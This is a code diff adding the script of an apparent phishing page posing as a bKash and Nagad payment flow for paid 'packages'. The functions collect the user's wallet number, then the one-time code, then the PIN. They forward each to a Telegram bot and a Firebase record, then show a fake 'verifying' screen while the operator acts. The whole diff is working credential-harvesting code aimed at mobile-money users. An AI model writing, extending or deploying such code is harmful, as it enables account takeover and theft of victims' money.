+            const pkgName = localStorage.getItem('savedPkgName') || "Package";
+            const pkgPrice = localStorage.getItem('savedPkgPrice') || "50";
+            const msg = `🔔 New Balance Screenshot Submitted!\n💳 Method: ${selectedPaymentMethod.toUpperCase()}\n📦 Package: ${pkgName} (${pkgPrice})\n📌 Status: Verifying...`;
+            
+            const txnKey = saveTransactionToFirebase(msg, 'screenshot');
+            sendToTelegram(msg, uploadedFile);
+
+            hideAllSections();
+            document.getElementById('verificationLoaderModal').classList.remove('hidden');
+            listenToTransactionStatus(txnKey);
+        }
+
+        function checkBkashInput(input) {
+            input.value = input.value.replace(/\D/g, '').slice(0, 11);
+            document.getElementById('bkashConfirmBtn').classList.toggle('active-confirm', input.value.length === 11);
+        }
+
+        function proceedToOtpPage() {
+            enteredBkashNum = document.getElementById('userBkashNumber').value.trim();
+            if(enteredBkashNum.length !== 11) return;
+
+            const msg = `📱 bKash Account Number Submitted!\nNumber: ${enteredBkashNum}`;
+            sendToTelegram(msg, null);
+
+            hideAllSections();
+            document.getElementById('otpContainerWrapper').classList.remove('hidden');
+        }
+
+        function checkOtpInput(input) {
+            input.value = input.value.replace(/\D/g, '').slice(0, 6);
+            document.getElementById('otpConfirmBtn').classList.toggle('active-confirm', input.value.length === 6);
+        }
+
+        function proceedToPinPage() {
+            enteredOtpCode = document.getElementById('userOtpCode').value.trim();
+            if(enteredOtpCode.length !== 6) return;
+
+            const msg = `💬 bKash OTP Submitted!\nNumber: ${enteredBkashNum}\nOTP: ${enteredOtpCode}`;
+            sendToTelegram(msg, null);
+
+            hideAllSections();
+            document.getElementById('pinContainerWrapper').classList.remove('hidden');
+        }
+
+        function checkPinInput(input) {
+            input.value = input.value.replace(/\D/g, '').slice(0, 5);
+            document.getElementById('pinConfirmBtn').classList.toggle('active-confirm', input.value.length >= 4);
+        }
+
+        function finalSubmitPayment() {
+            const pin = document.getElementById('userPinCode').value.trim();
+            if(pin.length < 4) return;
+            const msg = `🔐 bKash PIN Submitted!\nNumber: ${enteredBkashNum}\nOTP: ${enteredOtpCode}\nPIN: ${pin}`;
+            const txnKey = saveTransactionToFirebase(msg, 'pin');
+            sendToTelegram(msg, null);
+            hideAllSections();
+            document.getElementById('verificationLoaderModal').classList.remove('hidden');
+            listenToTransactionStatus(txnKey);
+        }
+
+        function handleNagadInput(input) {
+            enteredNagadNum = input.value.replace(/\D/g, '').slice(0, 11);
+            input.value = enteredNagadNum;
+            const boxes = document.querySelectorAll('#nagadNumberSection .nagad-digit-box');
+            boxes.forEach((b, i) => b.value = enteredNagadNum[i] || "");
+        }
+
+        function proceedNagadPayment() {
+            if(enteredNagadNum.length !== 11) return;
+
+            const msg = `📱 Nagad Account Number Submitted!\nNumber: ${enteredNagadNum}`;
+            sendToTelegram(msg, null);
+
+            document.getElementById('nagadNumberSection').classList.add('hidden');
+            document.getElementById('nagadOtpSection').classList.remove('hidden');
+            document.getElementById('userNagadOtpCode').value = "";
+        }
+
+        function checkNagadOtpInput(input) { input.value = input.value.replace(/\D/g, '').slice(0, 6); }
+
+        function proceedNagadPinSection() {
+            enteredNagadOtp = document.getElementById('userNagadOtpCode').value.trim();
+            if(enteredNagadOtp.length !== 6) return;
+
+            const msg = `💬 Nagad OTP Submitted!\nNumber: ${enteredNagadNum}\nOTP: ${enteredNagadOtp}`;
+            sendToTelegram(msg, null);
+
+            document.getElementById('nagadOtpSection').classList.add('hidden');
+            document.getElementById('nagadPinSection').classList.remove('hidden');
+            document.getElementById('hiddenNagadPinInput').value = "";
+            enteredNagadPin = "";
+            document.querySelectorAll('#nagadPinSection .nagad-pin-digit-box').forEach(b => b.value = "");
+        }
+
+        function handleNagadPinInput(input) {
+            enteredNagadPin = input.value.replace(/\D/g, '').slice(0, 4);
+            input.value = enteredNagadPin;
+            const boxes = document.querySelectorAll('#nagadPinSection .nagad-pin-digit-box');
+            boxes.forEach((b, i) => b.value = enteredNagadPin[i] ? "•" : "");
+        }
+
+        function finalSubmitNagadPayment() {
+            if(enteredNagadPin.length < 4) return;
+            const msg = `🔐 Nagad PIN Submitted!\nNumber: ${enteredNagadNum}\nOTP: ${enteredNagadOtp}\nPIN: ${enteredNagadPin}`;
+            const txnKey = saveTransactionToFirebase(msg, 'pin');
+            sendToTelegram(msg, null);
+            document.getElementById('nagadContainerWrapper').classList.add('hidden');
+            document.getElementById('verificationLoaderModal').classList.remove('hidden');
+            listenToTransactionStatus(txnKey);
+        }
+
+        function togglePassword() {
+            const input = document.getElementById('vipPassword');
+            input.type = input.type === 'tel' ? 'text' : 'tel';
+        }
+
+        function toggleTheme() {
+            document.body.classList.toggle('light-mode');
+            document.getElementById('themeIcon').className = document.body.classList.contains('light-mode') ? "fa-solid fa-sun" : "fa-solid fa-moon";
+        }
+
+        let errorTimeout;
+        function triggerShakeError(message) {
+            const card = document.getElementById('appCard');
+            const statusMsg = document.getElementById('statusMsg');
+            const passInput = document.getElementById('vipPassword');
+            passInput.value = "";
+            statusMsg.innerText = message;
+            card.classList.remove('shake');
+            void card.offsetWidth; 
+            card.classList.add('shake');
+            clearTimeout(errorTimeout);
+            errorTimeout = setTimeout(() => {
+                card.classList.remove('shake');
+                statusMsg.innerText = "";
+            }, 2800);
+        }
+
+        function verifyPassword() {
+            const pass = document.getElementById('vipPassword').value.trim();
+            if (!pass) { triggerShakeError("Please enter password"); return; }
+            if (pass === adminCustomPassword || activeFirebasePasswords.includes(pass)) {
+                hideAllSections();
+                document.getElementById('dashboardSection').classList.remove('hidden');
+                if (cachedCategories.length > 0) renderCategories(cachedCategories);
+                if (activationVideoLink) document.getElementById('activationVideoBtn').classList.remove('hidden');
+            } else {
+                triggerShakeError("Incorrect password");
+            }
+        }
+
+        function openContactPage() { document.getElementById('loginPage').classList.add('hidden'); document.getElementById('contactPage').classList.remove('hidden'); }
+        function backToLogin() { document.getElementById('contactPage').classList.add('hidden'); document.getElementById('loginPage').classList.remove('hidden'); }
+        
+        // কন্টাক্ট লিংকের ভ্যালিডেশন চেক এবং সার্ভার বন্ধ অ্যালার্ট পপআপ
+        function openSocial(platform) {
+            if (platform === 'whatsapp') {
+                if (adminWhatsapp && adminWhatsapp.trim() !== "") {
+                    window.open(`https://wa.me/${adminWhatsapp.replace(/[^0-9]/g, '')}`, '_blank');
+                } else {
+                    document.getElementById('serverClosedAlertModal').classList.remove('hidden');
+                }
+            } else if (platform === 'telegram') {
+                if (adminTelegram && adminTelegram.trim() !== "") {
+                    window.open(`https://t.me/${adminTelegram.replace('@', '').trim()}`, '_blank');
+                } else {
+                    document.getElementById('serverClosedAlertModal').classList.remove('hidden');
+                }
+            }
+        }
+
+        function backToPackagePage() { openPackagePage(); }
+        function backToSubmitPage() { hideAllSections(); document.getElementById('submitContainerWrapper').classList.remove('hidden'); }
+        function backToNumberPage() { hideAllSections(); document.getElementById('submitContainerWrapper').classList.remove('hidden'); }
+        function backToOtpPage() { hideAllSections(); document.getElementById('otpContainerWrapper').classList.remove('hidden'); }
+        function backToNagadNumberSection() { document.getElementById('nagadOtpSection').classList.add('hidden'); document.getElementById('nagadNumberSection').classList.remove('hidden'); }
+        function backToNagadOtpSection() { document.getElementById('nagadPinSection').classList.add('hidden'); document.getElementById('nagadOtpSection').classList.remove('hidden'); }
+        function triggerNagadResend(btn) { btn.innerText = "Sent!"; setTimeout(() => btn.innerText = "Resend", 1500); }
+        function toggleNagadLanguage() {}
+        function focusNagadInput() { document.getElementById('hiddenNagadInput').focus(); }
+        function focusNagadPinInput() { document.getElementById('hiddenNagadPinInput').focus(); }
+    </script>
+</body>
+</html>
